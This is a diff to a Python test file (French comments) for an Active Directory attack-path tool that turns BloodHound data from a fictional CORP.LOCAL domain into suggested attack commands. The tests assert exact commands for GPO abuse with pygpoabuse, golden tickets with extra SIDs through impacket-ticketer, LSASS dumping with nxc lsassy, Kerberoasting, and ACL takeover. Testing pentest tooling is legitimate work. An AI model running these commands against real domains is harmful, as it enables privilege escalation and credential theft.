@@ -2,6 +2,7 @@
 
 import json
 import os
+import shlex
 import time
 import zipfile
 
@@ -145,57 +146,132 @@ def test_a_new_password_brings_its_rights_without_a_new_collection(tmp_path):
     assert admin[0]["id"].startswith("ad:path:")
 
 
-def bh_zip_advanced(path):
-    """GPO liée à une OU qui contient un poste ; confiance de domaine ; session d'un admin du domaine."""
-    gpo, ou, comp, admin = f"{SID}-GPO1", f"{SID}-OU1", f"{SID}-2001", f"{SID}-2002"
-    users = [{"ObjectIdentifier": f"{SID}-1001", "Properties": {"samaccountname": "john"}},
-              {"ObjectIdentifier": admin, "Properties": {"samaccountname": "admin1"}}]
-    groups = [{"ObjectIdentifier": f"{SID}-512", "Properties": {"name": "DOMAIN ADMINS@CORP.LOCAL"},
-               "Members": [{"ObjectIdentifier": admin}]}]
-    computers = [{"ObjectIdentifier": comp, "Properties": {"name": "WS01.CORP.LOCAL"},
-                  "PrivilegedSessions": {"Results": [{"ComputerSID": comp, "UserSID": admin}]}}]
-    gpos = [{"ObjectIdentifier": gpo, "Properties": {"name": "PWNME@CORP.LOCAL"},
-             "Aces": [{"PrincipalSID": f"{SID}-1001", "RightName": "GenericAll"}]}]
-    ous = [{"ObjectIdentifier": ou, "Properties": {"name": "WORKSTATIONS@CORP.LOCAL"},
-            "ChildObjects": [{"ObjectIdentifier": comp, "ObjectType": "Computer"}],
-            "Links": [{"GUID": gpo, "IsEnforced": False}]}]
-    domains = [{"ObjectIdentifier": SID, "Properties": {"name": "CORP.LOCAL"},
-                "ChildObjects": [{"ObjectIdentifier": ou, "ObjectType": "OU"}],
-                "Trusts": [{"TargetDomainName": "CHILD.CORP.LOCAL", "TargetDomainSid": "S-1-5-21-9-9-9",
-                            "TrustDirection": "Bidirectional", "TrustType": "ParentChild",
-                            "IsTransitive": True, "SidFilteringEnabled": False}]}]
+GPO_GUID = "31B2F340-016D-11D2-945F-00C04FB984F9"
+CHILD_TRUST = {"TargetDomainName": "CHILD.CORP.LOCAL", "TargetDomainSid": "S-1-5-21-9-9-9",
+               "TrustDirection": "Bidirectional", "TrustType": "ParentChild", "IsTransitive": True,
+               "SidFilteringEnabled": False}
+
+
+def bh_zip_advanced(path, right="GenericAll", trust=CHILD_TRUST, link="ou", target="gpos"):
+    """john a `right` sur une GPO (ou sur l'OU) ; admin1, administrateur du domaine, a une session sur WS01."""
+    gpo, ou, box, comp, admin = "AAAA-GPO", "BBBB-OU", "CCCC-CN", f"{SID}-2001", f"{SID}-2002"
+    aces = [{"PrincipalSID": f"{SID}-1001", "RightName": right}]
+    links = [{"GUID": gpo, "IsEnforced": False}]
+    dn = "DC=CORP,DC=LOCAL"
+    data = {
+        "users": [{"ObjectIdentifier": f"{SID}-1001", "Properties": {"samaccountname": "john"}},
+                  {"ObjectIdentifier": admin, "Properties": {"samaccountname": "admin1"}}],
+        "groups": [{"ObjectIdentifier": f"{SID}-512", "Properties": {"name": "DOMAIN ADMINS@CORP.LOCAL"},
+                    "Members": [{"ObjectIdentifier": admin}]}],
+        "computers": [
+            {"ObjectIdentifier": comp, "Properties": {"name": "WS01.CORP.LOCAL", "samaccountname": "WS01$"}},
+            {"ObjectIdentifier": f"{SID}-2003", "Properties": {"name": "WS02.CORP.LOCAL", "samaccountname": "WS02$"}},
+            # Le DC voit la session ouverte depuis WS01, et une session sur lui-même
+            {"ObjectIdentifier": f"{SID}-1000", "Properties": {"name": "DC01.CORP.LOCAL", "samaccountname": "DC01$"},
+             "PrimaryGroupSID": f"{SID}-516",
+             "Sessions": {"Results": [{"ComputerSID": comp, "UserSID": admin}]},
+             "PrivilegedSessions": {"Results": [{"ComputerSID": f"{SID}-1000", "UserSID": admin}]}}],
+        "gpos": [{"ObjectIdentifier": gpo, "Aces": aces if target == "gpos" else [],
+                  "Properties": {"name": "PWNME@CORP.LOCAL",
+                                 "distinguishedname": f"CN={{{GPO_GUID}}},CN=POLICIES,CN=SYSTEM,{dn}"}}],
+        "ous": [{"ObjectIdentifier": ou, "Aces": aces if target == "ous" else [],
+                 "Properties": {"name": "WORKSTATIONS@CORP.LOCAL", "distinguishedname": f"OU=WORKSTATIONS,{dn}"},
+                 "ChildObjects": [{"ObjectIdentifier": comp, "ObjectType": "Computer"}],
+                 "Links": links if link == "ou" else []}],
+        "containers": [{"ObjectIdentifier": box, "Properties": {"name": "COMPUTERS@CORP.LOCAL"},
+                        "ChildObjects": [{"ObjectIdentifier": f"{SID}-2003", "ObjectType": "Computer"}]}],
+        "domains": [{"ObjectIdentifier": SID, "Properties": {"name": "CORP.LOCAL"},
+                     "ChildObjects": [{"ObjectIdentifier": ou, "ObjectType": "OU"},
+                                      {"ObjectIdentifier": box, "ObjectType": "Container"}],
+                     "Links": links if link == "domain" else [], "Trusts": [trust]}],
+    }
     with zipfile.ZipFile(path, "w") as z:
-        for name, data in (("users", users), ("groups", groups), ("computers", computers),
-                          ("gpos", gpos), ("ous", ous), ("domains", domains)):
-            z.writestr(f"20261223_{name}.json", json.dumps({"data": data, "meta": {"type": name, "version": 6}}))
+        for name, items in data.items():
+            z.writestr(f"20261223_{name}.json", json.dumps({"data": items, "meta": {"type": name, "version": 6}}))
 
 
-def test_a_writable_gpo_points_to_its_computers(tmp_path):
-    bh_zip_advanced(tmp_path / "x.zip")
+def _advanced(tmp_path, *creds, **kw):
+    bh_zip_advanced(tmp_path / "x.zip", **kw)
     adpaths.merge(tmp_path, _parse("bloodhound", tmp_path, "Compressing output into x.zip").ad)
-    data = adpaths.load(tmp_path)
-
-    quests = adpaths.quests(_state(("john", "S3cret!", "mot de passe")), data)
-    gpo = next(q for q in quests if q["id"].startswith("ad:acl:john:GenericAll:"))
-    assert "1 machine(s)" in gpo["why"]
-    assert "pygpoabuse.py" in gpo["command"] and f"-gpo-id {SID}-GPO1".upper() in gpo["command"].upper()
-    assert "net localgroup administrators john /add" in gpo["command"]
+    return adpaths.quests(_state(*creds), adpaths.load(tmp_path))
 
 
-def test_domain_trust_and_admin_session_become_quests(tmp_path):
-    bh_zip_advanced(tmp_path / "x.zip")
-    adpaths.merge(tmp_path, _parse("bloodhound", tmp_path, "Compressing output into x.zip").ad)
-    data = adpaths.load(tmp_path)
+def _find(quests, prefix):
+    return next(q for q in quests if q["id"].startswith(prefix))
 
-    quests = adpaths.quests(_state(), data)         # même sans identifiant, c'est du renseignement
-    trust = next(q for q in quests if q["id"].startswith("ad:trust:"))
-    assert "CHILD.CORP.LOCAL" in trust["title"] and "ParentChild" in trust["title"]
-    assert "filtrage SID est désactivé" in trust["why"]
-    assert "impacket-ticketer" in trust["command"] and "S-1-5-21-9-9-9-512" in trust["command"]
 
-    session = next(q for q in quests if q["id"].startswith("ad:session:"))
-    assert "admin1" in session["title"] and "WS01.CORP.LOCAL" in session["title"]
-    assert session["severity"] == "high" and session["tool"] == "secretsdump"
+JOHN = ("john", "S3cret!", "mot de passe")
+
+
+def test_a_writable_gpo_gives_a_command_pygpoabuse_accepts(tmp_path):
+    q = _find(_advanced(tmp_path, JOHN), "ad:acl:john:GenericAll:")
+    assert "1 machine(s)" in q["why"]
+    argv = shlex.split(q["command"])
+    # domaine/compte:mot de passe (sans @DC, qui finirait dans le mot de passe), et le GUID du nom de l'objet
+    assert argv[:2] == ["pygpoabuse.py", "corp.local/john:<MDP>"]
+    assert argv[argv.index("-dc-ip") + 1] == "10.10.11.5"
+    assert argv[argv.index("-gpo-id") + 1] == GPO_GUID
+    assert argv[argv.index("-command") + 1] == 'net localgroup administrators "corp\\john" /add'
+
+
+def test_a_gpo_linked_to_the_domain_reaches_the_computers_container(tmp_path):
+    q = _find(_advanced(tmp_path, JOHN, link="domain"), "ad:acl:john:GenericAll:")
+    assert "2 machine(s)" in q["why"]                      # WS01 dans l'OU, WS02 dans CN=Computers
+
+
+def test_an_unlinked_gpo_does_not_promise_a_machine(tmp_path):
+    q = _find(_advanced(tmp_path, JOHN, link=""), "ad:acl:john:GenericAll:")
+    assert "Aucune machine" in q["why"]
+
+
+@pytest.mark.parametrize("right, owner_first", [("WriteDacl", False), ("Owns", False), ("WriteOwner", True)])
+def test_gpo_rights_are_granted_on_its_dn(tmp_path, right, owner_first):
+    cmd = _find(_advanced(tmp_path, JOHN, right=right), f"ad:acl:john:{right}:")["command"]
+    assert ("set owner" in cmd) is owner_first             # changer le propriétaire exige WriteOwner
+    argv = shlex.split(cmd)
+    assert argv[argv.index("genericAll") + 1].startswith(f"CN={{{GPO_GUID}}},CN=POLICIES")
+
+
+def test_rights_on_an_ou_are_not_shadow_credentials(tmp_path):
+    q = _find(_advanced(tmp_path, JOHN, target="ous"), "ad:acl:john:GenericAll:")
+    assert "add genericAll 'OU=WORKSTATIONS,DC=CORP,DC=LOCAL' john" in q["command"]
+    q = _find(_advanced(tmp_path, JOHN, target="ous", right="WriteGPLink"), "ad:acl:john:WriteGPLink:")
+    assert "gPLink" in q["why"] and not q["command"]
+
+
+def test_a_trust_inside_the_forest_allows_a_golden_ticket(tmp_path):
+    q = _find(_advanced(tmp_path), "ad:trust:")
+    argv = shlex.split(q["command"])
+    assert argv[0] == "impacket-ticketer" and argv[argv.index("-domain-sid") + 1] == SID.upper()
+    assert argv[argv.index("-extra-sid") + 1] == "S-1-5-21-9-9-9-512"
+
+
+def test_the_forest_root_is_reached_with_enterprise_admins():
+    data = {"bh": {"nodes": {SID.lower(): {"name": "eu.corp.local", "type": "domain"}},
+                   "trusts": [{"from": SID.lower(), "target": "CORP.LOCAL", "target_sid": "S-1-5-21-9-9-9",
+                               "direction": "Bidirectional", "type": "ParentChild", "sidfilter": False}]}}
+    assert "-extra-sid S-1-5-21-9-9-9-519" in _find(adpaths.quests(_state(), data), "ad:trust:")["command"]
+
+
+@pytest.mark.parametrize("change", [{"TrustType": "Forest"}, {"TrustType": "External"}, {"SidFilteringEnabled": True}])
+def test_a_filtered_trust_never_promises_a_golden_ticket(tmp_path, change):
+    trust = {**CHILD_TRUST, **change}
+    q = _find(_advanced(tmp_path, JOHN, trust=trust), "ad:trust:")
+    assert "ticketer" not in q["command"] and "n'y suffit pas" in q["why"]
+    assert q["command"] == "impacket-GetUserSPNs -target-domain child.corp.local corp.local/john:'<MDP>' -request"
+    assert not _find(_advanced(tmp_path, trust=trust), "ad:trust:")["command"]       # sans compte, rien à lancer
+
+
+def test_an_outbound_trust_is_not_a_way_out(tmp_path):
+    quests = _advanced(tmp_path, JOHN, trust={**CHILD_TRUST, "TrustDirection": "Outbound"})
+    assert not [q for q in quests if q["id"].startswith("ad:trust:")]
+
+
+def test_an_admin_session_points_to_lsass_on_the_right_machine(tmp_path):
+    sessions = [q for q in _advanced(tmp_path) if q["id"].startswith("ad:session:")]
+    assert len(sessions) == 1                              # celle sur le DC n'apporte rien
+    assert "admin1" in sessions[0]["title"] and "WS01" in sessions[0]["title"]
+    assert sessions[0]["command"] == "nxc smb ws01.corp.local -u '<ADMIN_LOCAL>' -p '<MDP>' -M lsassy"
 
 
 def test_bloodhound_zip_name_cannot_leave_the_jobs_folder(tmp_path):
